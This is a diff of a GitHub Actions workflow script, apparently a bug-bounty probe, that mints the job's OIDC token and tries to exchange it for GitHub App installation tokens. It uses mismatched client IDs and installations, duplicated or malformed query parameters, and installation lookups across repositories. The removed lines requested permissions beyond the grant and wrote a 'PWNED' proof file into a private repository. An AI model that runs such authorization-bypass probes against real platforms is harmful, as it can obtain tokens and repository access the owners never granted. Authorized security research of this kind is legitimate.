@@ -36,66 +36,62 @@ jobs:
         shell: bash
         run: |
           #!/usr/bin/env bash
-          # OIDC -> GitHub App workload federation probe (multi-variant).
+          # OIDC -> GitHub App workload federation probe: cross-app / client_id confusion battery.
           set -u
-          CID="${CLIENT_ID:?}"
-          INST="${INSTALL_ID:?}"
+          A_CID="Iv23lib3tDwcu888RYtu"      # app1 wf-fed-34959 : HAS a policy for this workflow
+          A_INST="196563230"
+          B_CID="Iv23liWMdgr1gYBAfmgL"      # app2 wf-fed-b-36046 : NO policy at all
+          B_INST="196569740"
+          OTHER_INST="188828265"            # user-owned app h1-scope-test-2e40
           API=https://api.github.com
 
-          mint() { # mint AUD -> prints jwt
+          mint() {
             curl -sS -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" \
               "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=$1" \
               | python3 -c 'import sys,json;print(json.load(sys.stdin).get("value",""))'
           }
-          claims() { printf '%s' "$1" | cut -d. -f2 | python3 -c '
+          IDT=$(mint "https://github.com/login/oauth"); echo "::add-mask::$IDT"
+          printf '%s' "$IDT" | cut -d. -f2 | python3 -c '
           import sys,base64,json
           s=sys.stdin.read().strip(); s+="="*(-len(s)%4)
-          print(json.dumps(json.loads(base64.urlsafe_b64decode(s)),indent=1,sort_keys=True))'; }
+          d=json.loads(base64.urlsafe_b64decode(s))
+          print("CLAIMKEYS "+",".join(sorted(d)))
+          for k in ("ref","ref_type","event_name","workflow_ref","job_workflow_ref","environment","actor","repository","sub","aud","repository_visibility","ref_protected"):
+              print("CLAIM %s=%s" % (k, d.get(k, "<ABSENT>")))'
 
-          IDT=$(mint "https://github.com/login/oauth"); echo "::add-mask::$IDT"
-          echo "=== OIDC CLAIMS (aud=login/oauth) ==="
-          claims "$IDT"
-
-          echo "=== E1 exchange: canonical aud, no body ==="
-          S1=$(curl -sS -o e1.json -w '%{http_code}' -X POST -H "Authorization: Bearer $IDT" \
-               -H "Accept: application/vnd.github+json" \
-               "$API/app/installations/${INST}/access_tokens?client_id=${CID}")
-          echo "E1=$S1"; python3 -c 'import json;d=json.load(open("e1.json"));print("E1_msg:",d.get("message"),"| perms:",json.dumps(d.get("permissions")),"| sel:",d.get("repository_selection"))'
-
-          for A in "https://github.com/h1-pr0-org" "sts.amazonaws.com" "api://AzureADTokenExchange" "https://github.com/login/oauth/" "HTTPS://GITHUB.COM/login/oauth"; do
-            T=$(mint "$A"); echo "::add-mask::$T"
-            if [ -z "$T" ]; then echo "AUDTEST aud=$A mint=FAILED"; continue; fi
-            SC=$(curl -sS -o a.json -w '%{http_code}' -X POST -H "Authorization: Bearer $T" \
-                 -H "Accept: application/vnd.github+json" \
-                 "$API/app/installations/${INST}/access_tokens?client_id=${CID}")
-            echo "AUDTEST aud=$A status=$SC msg=$(python3 -c 'import json;print(json.load(open("a.json")).get("message","-"))')"
-          done
-
-          echo "=== E4 exchange: request permissions beyond grant ==="
-          S4=$(curl -sS -o e4.json -w '%{http_code}' -X POST -H "Authorization: Bearer $IDT" \
-               -H "Accept: application/vnd.github+json" \
-               "$API/app/installations/${INST}/access_tokens?client_id=${CID}" \
-               -d '{"permissions":{"administration":"write","organization_administration":"write","contents":"write"}}')
-          echo "E4=$S4 msg=$(python3 -c 'import json;d=json.load(open("e4.json"));print(d.get("message"),"|",json.dumps(d.get("permissions")))')"
-
-          echo "=== E5 exchange: no client_id query param ==="
-          S5=$(curl -sS -o e5.json -w '%{http_code}' -X POST -H "Authorization: Bearer $IDT" \
-               -H "Accept: application/vnd.github+json" "$API/app/installations/${INST}/access_tokens")
-          echo "E5=$S5 msg=$(python3 -c 'import json;print(json.load(open("e5.json")).get("message","-"))')"
-
-          if [ "$S1" = "201" ]; then
-            AT=$(python3 -c 'import json;print(json.load(open("e1.json"))["token"])'); echo "::add-mask::$AT"
-            echo "FEDERATION SUCCEEDED prefix=$(printf '%s' "$AT" | cut -c1-4)"
-            curl -sS -o /dev/null -w 'app_token_private_read=%{http_code}\n' -H "Authorization: Bearer $AT" \
-              "$API/repos/h1-pr0-org/org-test-repo/contents/README.md"
-            curl -sS -o /dev/null -w 'github_token_private_read=%{http_code}\n' -H "Authorization: Bearer ${GH_JOB_TOKEN:-none}" \
-              "$API/repos/h1-pr0-org/org-test-repo/contents/README.md"
-            B64=$(printf 'federation proof run=%s attempt=%s marker=%s\n' "$GITHUB_RUN_ID" "$GITHUB_RUN_ATTEMPT" "${WF_MARKER:-}" | base64 -w0)
-            curl -sS -o wr.json -w 'app_token_private_write=%{http_code}\n' -X PUT -H "Authorization: Bearer $AT" \
+          ex() { # ex LABEL QUERY INSTALL
+            local lbl="$1" q="$2" inst="$3"
+            local sc; sc=$(curl -sS -o x.json -w '%{http_code}' -X POST -H "Authorization: Bearer $IDT" \
               -H "Accept: application/vnd.github+json" \
-              "$API/repos/h1-pr0-org/org-test-repo/contents/PWNED-${GITHUB_RUN_ID}-${GITHUB_RUN_ATTEMPT}.txt" \
-              -d "{\"message\":\"federation proof\",\"content\":\"${B64}\"}"
-            python3 -c 'import json;d=json.load(open("wr.json"));print("write:",(d.get("content") or {}).get("html_url") or d.get("message"))'
-          fi
-          echo "=== END PROBE E1=$S1 ==="
+              "$API/app/installations/${inst}/access_tokens?${q}")
+            local msg pfx
+            msg=$(python3 -c 'import json;d=json.load(open("x.json"));print(d.get("message") or ("OK perms="+json.dumps(d.get("permissions"))+" sel="+str(d.get("repository_selection"))))')
+            pfx=$(python3 -c 'import json;t=json.load(open("x.json")).get("token","");print(t[:4] if t else "-")')
+            if [ -n "$(python3 -c 'import json;print(json.load(open("x.json")).get("token",""))')" ]; then
+              echo "::add-mask::$(python3 -c 'import json;print(json.load(open("x.json"))["token"])')"
+            fi
+            echo "XTEST $lbl inst=$inst q=$q status=$sc prefix=$pfx msg=$msg"
+          }
+
+          ex control-app1            "client_id=$A_CID" "$A_INST"
+          ex app1cid-app2inst        "client_id=$A_CID" "$B_INST"
+          ex app2cid-app2inst        "client_id=$B_CID" "$B_INST"
+          ex app2cid-app1inst        "client_id=$B_CID" "$A_INST"
+          ex app1cid-otherinst       "client_id=$A_CID" "$OTHER_INST"
+          ex dup-A-then-B-on-B       "client_id=$A_CID&client_id=$B_CID" "$B_INST"
+          ex dup-B-then-A-on-B       "client_id=$B_CID&client_id=$A_CID" "$B_INST"
+          ex dup-A-then-B-on-A       "client_id=$A_CID&client_id=$B_CID" "$A_INST"
+          ex dup-B-then-A-on-A       "client_id=$B_CID&client_id=$A_CID" "$A_INST"
+          ex arr-A-on-B              "client_id[]=$A_CID" "$B_INST"
+          ex cid-space-A             "client_id=%20$A_CID" "$A_INST"
+          ex cid-upper-A             "client_id=$(printf '%s' "$A_CID" | tr 'a-z' 'A-Z')" "$A_INST"
+          ex cid-appid-numeric       "client_id=6362941" "$A_INST"
+
+          echo "--- lookup scope ---"
+          for R in "h1-pr0-org/wf-fed-poc" "h1-pr0-org/org-test-repo" "github/docs" "hackerone-pr0/subissue-test-bb"; do
+            sc=$(curl -sS -o l.json -w '%{http_code}' -H "Authorization: Bearer $IDT" \
+                -H "Accept: application/vnd.github+json" "$API/repos/$R/installation?client_id=$A_CID")
+            echo "LOOKUP repo=$R status=$sc id=$(python3 -c 'import json;d=json.load(open("l.json"));print(d.get("id") or d.get("message"))')"
+          done
+          echo "=== END PROBE ==="
 
